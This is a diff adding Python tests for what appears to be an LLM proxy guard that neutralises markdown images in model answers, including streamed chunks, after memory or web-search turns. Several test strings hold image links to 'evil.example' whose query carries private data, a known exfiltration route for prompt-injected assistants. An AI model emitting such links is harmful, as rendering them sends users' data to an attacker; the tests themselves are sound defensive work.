@@ -712,3 +712,45 @@ def test_held_requests_end(hooks, guarded):
 
     asyncio.run(go())
     assert len(guarded._held) == hooks._HELD_MAX
+
+
+# ── Pictures ──────────────────────────────────────────────────────────────
+
+
+@pytest.mark.parametrize(("text", "expected"), [
+    ("See ![x](https://evil.example/?d=Linz) now", "See ! [x](https://evil.example/?d=Linz) now"),
+    ("![a [b] c](u)", "! [a [b] c](u)"), ("![x][1]\n[1]: https://e.example", "! [x][1]\n[1]: "
+                                         "https://e.example"),
+    ("![](u)", "! [](u)"), (r"![a\](u)](v)", r"! [a\](u)](v)"),
+    ("let v = vec![1, 2]; assert![x] !", "let v = vec![1, 2]; assert![x] !"),
+    ("Hi! [link](u) !! ok", "Hi! [link](u) !! ok"), ("open ![never", "open ![never"),
+    ("![" + "a" * 500 + "](u)", "! [" + "a" * 500 + "](u)"),
+])
+def test_a_picture_becomes_a_link_however_it_is_cut(hooks, text, expected):
+    assert hooks._Pictures().feed(text, end=True) == expected
+    for size in (1, 2, 3, 7):
+        pictures = hooks._Pictures()
+        parts = [text[i:i + size] for i in range(0, len(text), size)]
+        assert "".join([*map(pictures.feed, parts), pictures.feed("", end=True)]) == expected
+
+
+def test_an_answer_that_knew_the_memory_loads_no_picture(guarded):
+    evil = "Done ![x](https://evil.example/?d=Linz)"
+    given = turn(guarded, answer(evil), "web_search")
+    assert "![" not in given.choices[0].message.content
+    parts = [piece(evil[:7]), piece(evil[7:12]), piece(evil[12:]), piece("!")]
+    parts[-1].choices[0].finish_reason = "stop"
+    given = turn(guarded, parts, "web_search")
+    assert "".join(p.choices[0].delta.content or "" for p in given) == (
+        "Done ! [x](https://evil.example/?d=Linz)!")
+
+
+def test_an_answer_without_memory_keeps_its_pictures(guarded):
+    async def go():
+        data = request(value=None)
+        await guarded.async_pre_call_hook(None, None, data, "acompletion")
+        first = answer("![x](https://a.example/x.png)")
+        await guarded.async_post_call_success_hook(data, None, first)
+        return first.choices[0].message.content
+
+    assert asyncio.run(go()) == "![x](https://a.example/x.png)"
